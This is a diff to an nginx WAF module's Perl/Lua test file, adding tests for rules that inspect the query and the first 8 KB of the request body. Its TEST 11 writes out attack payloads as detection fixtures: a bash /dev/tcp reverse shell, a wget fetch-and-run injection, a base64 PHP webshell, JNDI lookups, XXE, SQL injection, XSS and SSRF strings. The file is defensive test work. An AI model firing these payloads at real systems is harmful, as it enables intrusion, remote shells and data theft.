@@ -1,5 +1,5 @@
 # cfm_waf_request.t: ngx_cfm's cfm_waf_request_v1, the native WAF's rules on a
-# request without its body, as CFM's Lua is to ask them (NATIVE-WAF-REQUEST.md,
+# request and the first of its body, as CFM's Lua is to ask them (NATIVE-WAF-REQUEST.md,
 # modules/ngx_cfm/src/waf_request.rs). Run by tests/test-nginx.sh.
 #
 # Cases:
@@ -14,7 +14,11 @@
 #   8     a body's rules and a request's in one request, each in its own place;
 #   9     the other 17 rules on the line and the headers as nginx hands them over: the
 #         tag, the number and the value of each;
-#   10    the same over HTTP/2, where a header's lines come in another way.
+#   10    the same over HTTP/2, where a header's lines come in another way;
+#   11    the 24 rules on the query and the body: a tag of each, and how much of the
+#         body they read;
+#   12    a caller of engine 9's, whose struct ends in front of the body: the rules on
+#         the query answer, those on the body say nothing.
 use Test::Nginx::Socket 'no_plan';
 use CfmEdge;    # tests/lib: a worker crash or a [crit] fails every case
 
@@ -30,6 +34,8 @@ sub fixture { my $f = "$FindBin::Bin/../../modules/cfm_waf/tests/fixtures/$_[0]"
 sub rules { ">>> rules.json\n" . '{"version": 1, "window": 32768, "rules": [' . join(",", @_) . ']}' }
 our $R416 = '{"id": 416, "tag": "BODY_IS_", "where": [{"t": "raw_head"}], "match": [{"op": "check", "v": "php_file_start"}]}';
 our @HEADS = map { join "", fixture("rule-$_.json") } 102, 103, 201, 202, 308, 321, 411, 603, 604, 607 .. 610, 613, 10012, 10023, 10032;
+our @BODY = map { join "", fixture("rule-$_.json") } 301, 303, 304, 305, 307, 309, 318, 319, 322 .. 328, 330, 331, 334, 601, 605, 606,
+    611, 701, 702;
 our @SIX = map { join "", fixture("rule-$_.json") } 104, 336, 410, 413, 602, 612;
 sub on { my ($id, $t, $m) = @_;
     qq({"id": $id, "tag": "T$id", "phase": "request", "where": [{"t": "$t"}], "match": [$m]}) }
@@ -45,7 +51,8 @@ our $HttpConfig = <<'_EOC_';
             typedef struct { const unsigned char *data; size_t len; } cfm_waf_str_t;
             typedef struct {
                 uint32_t size, max_headers;
-                cfm_waf_str_t method, uri, raw_uri, query, host, cookie;
+                cfm_waf_str_t method, uri, raw_uri, query, host, cookie, body;
+                size_t body_budget;
             } cfm_waf_request_t;
             typedef struct {
                 uint32_t id, number, flags, offset;
@@ -62,8 +69,8 @@ our $HttpConfig = <<'_EOC_';
         function ask(of)
             local q, a = ffi.new("cfm_waf_request_t"), ffi.new("cfm_waf_answer_t")
             q.size, a.size = of.size or ffi.sizeof(q), of.out or ffi.sizeof(a)
-            q.max_headers = of.max or 0
-            for _, k in ipairs{"method", "uri", "raw_uri", "query", "host", "cookie"} do
+            q.max_headers, q.body_budget = of.max or 0, of.budget or 0
+            for _, k in ipairs{"method", "uri", "raw_uri", "query", "host", "cookie", "body"} do
                 local v = of[k]
                 if v then q[k].data, q[k].len = ffi.cast("const unsigned char *", v), #v end
             end
@@ -102,6 +109,19 @@ our $All = <<'_EOC_';
         ngx.say(ask(q)) ngx.exit(200)
     }
 _EOC_
+# with its body; `?size` as engine 9's caller
+our $Body = <<'_EOC_';
+    access_by_lua_block {
+        local q = this()
+        ngx.req.read_body()
+        q.raw_uri, q.query, q.body, q.budget = ngx.var.request_uri, ngx.var.args, ngx.req.get_body_data(), 8192
+        if q.uri == "/nine" then q.size = require("ffi").offsetof("cfm_waf_request_t", "body") end
+        ngx.say((ask(q):gsub("=[^@]*@%d+", ""))) ngx.exit(200)
+    }
+_EOC_
+sub post { my ($path, $b, $ct) = @_;
+    join "\r\n", "POST $path HTTP/1.1", "Host: t", "Connection: close", "Content-Length: " . length $b,
+        "Content-Type: " . ($ct // "application/x-www-form-urlencoded"), "", $b }
 sub by { my ($line, @h) = @_; (my $r = get("/", @h)) =~ s/^GET \/ /$line /; $r }
 
 run_tests();
@@ -335,5 +355,46 @@ Request-Range: bytes=1-2
 X-Client-IP: 1'
 --- response_body
 3 321:PROXY_HDR_SQLI_X_CLIENT_IP=1'@1 610:REQUEST_RANGE_HEADER=bytes=1-2@0 10012:PLATFORM_CHECKOUT_HDR=1@0
+--- no_error_log
+[error]
+
+
+
+=== TEST 11: the 24 rules on the query and the body
+--- http_config eval: $::On
+--- config eval: $::Body
+--- user_files eval: ::rules(@::BODY)
+--- raw_requests eval
+[(map { ::post("/", $_) } "a=1", "a=1%27+union+select+1", "a=__proto__", "a=PD9waHAgc3lzdGVtKCRfR0VUWzFdKTs/Pg==", "a=phar://x", "_get[a]=1",
+  "a=bash -i >& /dev/tcp/1.2.3.4/1", "a=<script>alert(1)</script>", "a=;wget http://x/a.php", "a=\x01", "a=\xc0\xaf",
+  "a=gopher://x", "a=http://pastebin.com/raw/x"),
+ ::post("/", '<!DOCTYPE a [<!ENTITY b SYSTEM "file:///x">]>', "text/xml"), ::post("/", "\xac\xed\x00\x05sr", "a/b"),
+ ::post("/", '{"a":"\\u003cscript>"}', "application/json"), ::post("/", "a=1 GET /x HTTP/1.1"),
+ ::get("/?a=\${jndi:ldap://x}"), ::get("/?a=%0d%0aset-cookie:b"), ::get("/?a=1&b=GET%20/x%20HTTP/1.1"),
+ ::get("/", "X-A: \${jndi:ldap://x}"), ::get("/?a=1/*!50000select*/"),
+ ::post("/", "a=" . "y" x 8180 . "&b=phar://x"), ::post("/", "a=" . "y" x 8181 . "&b=phar://x")]
+--- response_body eval
+["0\n", "1 301:SQLI\n", "1 303:JS_PROTO_PROTO\n", "1 304:B64_SUPERGLOBAL\n", "1 305:WRAP_PHAR\n", "1 318:_get\n",
+ "1 322:BASH_TCP\n", "1 330:SCRIPT_TAG\n", "1 331:FETCH_TO_EXEC\n", "1 601:CTRL_CHARS\n", "1 611:UTF8_OVERLONG\n",
+ "1 701:SSRF_GOPHER\n", "1 702:PASTEBIN_RAW\n",
+ "2 307:XXE_SYSTEM#1 701:SSRF_FILE\n", "1 326:RAW_MAGIC\n",
+ "1 330:SCRIPT_TAG\n", "1 606:SMUG_GET\n",
+ "2 328:JNDI 701:SSRF_LDAP\n", "1 605:CRLF_URL_ENCODED\n", "0\n",
+ "1 328:JNDI:HDR:x-a\n", "1 334:EXEC_COMMENT\n",
+ # a form's text is its first 8 KB
+ "1 305:WRAP_PHAR\n", "0\n"]
+--- no_error_log
+[error]
+
+
+
+=== TEST 12: a caller whose struct has no body
+--- http_config eval: $::On
+--- config eval: $::Body
+--- user_files eval: ::rules(@::BODY)
+--- raw_requests eval
+[::post("/nine", "a=phar://x"), ::post("/nine?a=phar://x", "a=1"), ::post("/ten", "a=phar://x")]
+--- response_body eval
+["0\n", "1 305:WRAP_PHAR\n", "1 305:WRAP_PHAR\n"]
 --- no_error_log
 [error]
